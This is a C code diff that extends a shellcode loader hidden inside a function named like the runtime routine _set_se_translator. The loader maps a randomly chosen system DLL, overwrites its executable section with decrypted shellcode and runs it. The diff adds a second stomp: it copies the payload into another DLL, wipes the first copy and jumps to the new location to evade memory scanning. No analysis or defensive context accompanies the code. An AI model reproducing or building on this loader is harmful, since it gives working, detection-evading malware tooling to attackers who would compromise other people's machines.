@@ -314,6 +314,8 @@ void *_set_se_translator(void *translator)
 
     int target_idx = (int)(__rdtsc() % count);
 
+    // 2
+
     hFind = fFindFirstFileW(search_path, &wfd);
     int cur = 0;
     do {
@@ -364,28 +366,106 @@ void *_set_se_translator(void *translator)
                 DWORD sec_size = sec[j].Misc.VirtualSize;
 
                 if (sec_size >= sc_len) {
-                    unsigned char *target = base + sec[j].VirtualAddress;
-                    PVOID protect_addr = (PVOID)target;
+                    unsigned char *target1 = base + sec[j].VirtualAddress;
+                    PVOID protect_addr = (PVOID)target1;
                     SIZE_T protect_size = (SIZE_T)sc_len;
                     ULONG old_protect = 0;
 
                     fNtProtectVirtualMemory(fGetCurrentProcess(), &protect_addr, &protect_size, PAGE_READWRITE, &old_protect);
-                    memcpy(target, dec_buf, sc_len);
+                    memcpy(target1, dec_buf, sc_len);
                     fNtProtectVirtualMemory(fGetCurrentProcess(), &protect_addr, &protect_size, PAGE_EXECUTE_READ, &old_protect);
-
                     memset(dec_buf, 0, sc_len);
                     fFindClose(hFind);
 
-                    void (*exec)(void) = (void (*)(void))target;
-                    exec();
+                    int target_idx2 = (int)(__rdtsc() % count);
+                    if (count > 1) {
+                        while (target_idx2 == target_idx)
+                            target_idx2 = (int)(__rdtsc() % count);
+                    }
 
+                    hFind = fFindFirstFileW(search_path, &wfd);
+                    int cur2 = 0;
+                    int done = 0;
+                    do {
+                        if (is_excluded_w(wfd.cFileName) || is_dll_loaded(wfd.cFileName, peb))
+                            continue;
+                        if (cur2++ != target_idx2)
+                            continue;
+
+                        WCHAR full_path2[MAX_PATH];
+                        int pi2 = 0;
+                        while (sys_dir[pi2]) { full_path2[pi2] = sys_dir[pi2]; pi2++; }
+                        full_path2[pi2++] = '\\';
+                        int fi2 = 0;
+                        while (wfd.cFileName[fi2]) { full_path2[pi2++] = wfd.cFileName[fi2++]; }
+                        full_path2[pi2] = 0;
+
+                        HANDLE hFile2 = fCreateFileW(full_path2, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+                        if (hFile2 == INVALID_HANDLE_VALUE)
+                            break;
+
+                        HANDLE hSection2 = NULL;
+                        status = fNtCreateSection(&hSection2, SECTION_ALL_ACCESS, NULL, NULL, PAGE_READONLY, SEC_IMAGE, hFile2);
+                        fCloseHandle(hFile2);
+
+                        if (!NT_SUCCESS(status))
+                            break;
+
+                        PVOID base_addr2 = NULL;
+                        SIZE_T view_size2 = 0;
+                        status = fNtMapViewOfSection(hSection2, fGetCurrentProcess(), &base_addr2, 0, 0, NULL, &view_size2, 1, 0, PAGE_READWRITE);
+                        fCloseHandle(hSection2);
+
+                        if (!NT_SUCCESS(status))
+                            break;
+
+                        unsigned char *base2 = (unsigned char *)base_addr2;
+                        IMAGE_DOS_HEADER *dos2 = (IMAGE_DOS_HEADER *)base2;
+                        if (dos2->e_magic != 0x5A4D)
+                            break;
+
+                        IMAGE_NT_HEADERS *nt2 = (IMAGE_NT_HEADERS *)(base2 + dos2->e_lfanew);
+                        IMAGE_SECTION_HEADER *sec2 = IMAGE_FIRST_SECTION(nt2);
+                        int k;
+
+                        for (k = 0; k < nt2->FileHeader.NumberOfSections; k++) {
+                            if (sec2[k].Characteristics & IMAGE_SCN_MEM_EXECUTE) {
+                                if (sec2[k].Misc.VirtualSize >= sc_len) {
+                                    unsigned char *target2 = base2 + sec2[k].VirtualAddress;
+                                    PVOID pa2 = (PVOID)target2;
+                                    SIZE_T ps2 = (SIZE_T)sc_len;
+                                    ULONG op2 = 0;
+
+                                    fNtProtectVirtualMemory(fGetCurrentProcess(), &pa2, &ps2, PAGE_READWRITE, &op2);
+                                    memcpy(target2, target1, sc_len);
+                                    fNtProtectVirtualMemory(fGetCurrentProcess(), &pa2, &ps2, PAGE_EXECUTE_READ, &op2);
+
+                                    protect_addr = (PVOID)target1;
+                                    protect_size = (SIZE_T)sc_len;
+                                    fNtProtectVirtualMemory(fGetCurrentProcess(), &protect_addr, &protect_size, PAGE_READWRITE, &old_protect);
+                                    memset(target1, 0, sc_len);
+                                    fNtProtectVirtualMemory(fGetCurrentProcess(), &protect_addr, &protect_size, PAGE_EXECUTE_READ, &old_protect);
+
+                                    fFindClose(hFind);
+
+                                    void (*exec)(void) = (void (*)(void))target2;
+                                    exec();
+
+                                    return (void *)0;
+                                }
+                            }
+                        }
+                        break;
+                    } while (fFindNextFileW(hFind, &wfd));
+
+                    fFindClose(hFind);
                     return (void *)0;
                 }
             }
         }
         break;
     } while (fFindNextFileW(hFind, &wfd));
-
+ 
     fFindClose(hFind);
     memset(dec_buf, 0, sc_len);
     return (void *)0;
